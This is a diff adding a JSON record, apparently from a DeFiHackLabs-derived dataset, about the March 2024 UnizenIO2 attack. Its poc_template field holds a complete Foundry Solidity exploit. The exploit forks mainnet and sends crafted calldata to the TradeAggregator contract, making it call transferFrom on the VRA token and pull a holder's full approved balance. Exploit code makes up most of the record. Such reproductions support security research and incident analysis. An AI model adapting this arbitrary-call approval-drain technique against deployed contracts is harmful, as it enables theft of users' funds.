@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20240301_unizenio2",
+  "slug": "unizenio2_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UnizenIO2",
+  "attack_date": "2024-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "UnizenIO2 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$2M\n// Attacker : https://etherscan.io/address/0x2ad8aed847e8d4d3da52aabb7d0f5c25729d10df\n// Vuln Contract : https://etherscan.io/address/0xd3f64baa732061f8b3626ee44bab354f854877ac\n// One of the attack txs : https://app.blocksec.com/explorer/tx/eth/0xdd0636e2598f4d7b74f364fedb38f334365fd956747a04a6dd597444af0bc1c0\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1766274000534004187\n// https://twitter.com/AnciliaInc/status/1766261463025684707\n\ninterface ITradeAggregator {\n    // I've written following structs based on regular swap txs to TradeAggregator\n    struct Info {\n        address to;\n        uint256 structMember2; // not sure what this struct member represents\n        address token;\n        uint256 structMember3;\n        uint256 structMember4;\n        uint256 structMember5;\n        string uuid;\n        uint256 apiId;\n        uint256 userPSFee;\n    }\n\n    struct Call {\n        address target;\n        uint256 amount;\n        bytes data;\n    }\n}\n\ncontract ContractTest is Test {\n    ITradeAggregator private constant TradeAggregator = ITradeAggregator(0xd3f64BAa732061F8B3626ee44bab354f854877AC);\n    IERC20 private constant VRA = IERC20(0xF411903cbC70a74d22900a5DE66A2dda66507255);\n    address private constant tokenHolder = 0x12fe4bC7D0B969055F763C5587F2ED0cA1b334f3;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_393_360);\n        vm.label(address(TradeAggregator), \"TradeAggregator\");\n        vm.label(address(VRA), \"VRA\");\n        vm.label(address(tokenHolder), \"tokenHolder\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Exploiter VRA balance before attack\", VRA.balanceOf(address(this)), VRA.decimals());\n\n        ITradeAggregator.Info memory info = ITradeAggregator.Info({\n            to: address(this),\n            structMember2: 0,\n            token: address(VRA),\n            structMember3: 1,\n            structMember4: 0,\n            structMember5: 186_783_104_413_296_096,\n            uuid: \"UNIZEN-CLI\",\n            apiId: 17,\n            userPSFee: 1875\n        });\n\n        bytes memory callData = abi.encodeWithSignature(\n            \"transferFrom(address,address,uint256)\",\n            tokenHolder,\n            address(TradeAggregator),\n            // 41_611_328_550_535_574_847_488 - amount was transfered from the token holder to TradeAggregator in attack tx.\n            // Allowance is set to max so transfer everything.\n            VRA.balanceOf(tokenHolder)\n        );\n\n        ITradeAggregator.Call memory call = ITradeAggregator.Call({target: address(VRA), amount: 0, data: callData});\n\n        ITradeAggregator.Call[] memory calls = new ITradeAggregator.Call[](1);\n        calls[0] = call;\n\n        bytes memory data = abi.encodeWithSelector(bytes4(0x1ef29a02), info, calls);\n\n        // Call to flawed function\n        (bool success,) = address(TradeAggregator).call{value: 1 wei}(data);\n        require(success, \"Call to TradeAggregator not successful\");\n\n        emit log_named_decimal_uint(\"Exploiter VRA balance after attack\", VRA.balanceOf(address(this)), VRA.decimals());\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-03/UnizenIO2_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/AnciliaInc/status/1766261463025684707",
+      "https://twitter.com/Phalcon_xyz/status/1766274000534004187"
+    ]
+  }
+}
